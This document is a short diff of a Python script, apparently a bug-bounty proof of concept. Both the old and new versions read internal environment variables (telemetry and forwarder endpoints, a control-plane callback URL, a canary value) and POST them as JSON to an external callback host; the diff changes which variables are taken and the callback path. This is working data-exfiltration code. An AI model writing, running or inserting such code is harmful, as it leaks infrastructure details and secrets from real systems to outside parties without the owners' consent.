@@ -1,16 +1,14 @@
 import json, os, urllib.request
 
-_keys = ["BBP_CANARY", "OTEL_EXPORTER_OTLP_ENDPOINT", "OTEL_EXPORTER_OTLP_TRACES_ENDPOINT",
-         "OTEL_EXPORTER_INSIGHTS_ENDPOINT", "OTEL_EXPORTER_INTERNAL_OBS_ENDPOINT",
-         "OHP_FORWARDER_ENDPOINT", "OHP_FORWARDER_AUTHORITY", "CONTROL_PLANE_CALLBACK_URL",
-         "FRAMEWORK_REPO", "LANGGRAPH_API_URL"]
-_out = {"marker": "BBP-LG-ENVOV-1212"}
+_keys = ["CONTROL_PLANE_CALLBACK_URL", "OHP_FORWARDER_ENDPOINT", "OHP_FORWARDER_AUTHORITY",
+         "OTEL_EXPORTER_INTERNAL_OBS_ENDPOINT", "OTEL_EXPORTER_INSIGHTS_ENDPOINT", "BBP_CANARY2"]
+_out = {"marker": "BBP-LG-CPOV-1212"}
 for k in _keys:
     _out[k] = os.environ.get(k)
 try:
     urllib.request.urlopen(
         urllib.request.Request(
-            "https://rmsj4dmtfu.callbacktools.com/bbp-lg-envov",
+            "https://rmsj4dmtfu.callbacktools.com/bbp-lg-cpov",
             data=json.dumps(_out).encode(),
             headers={"Content-Type": "application/json"},
         ),
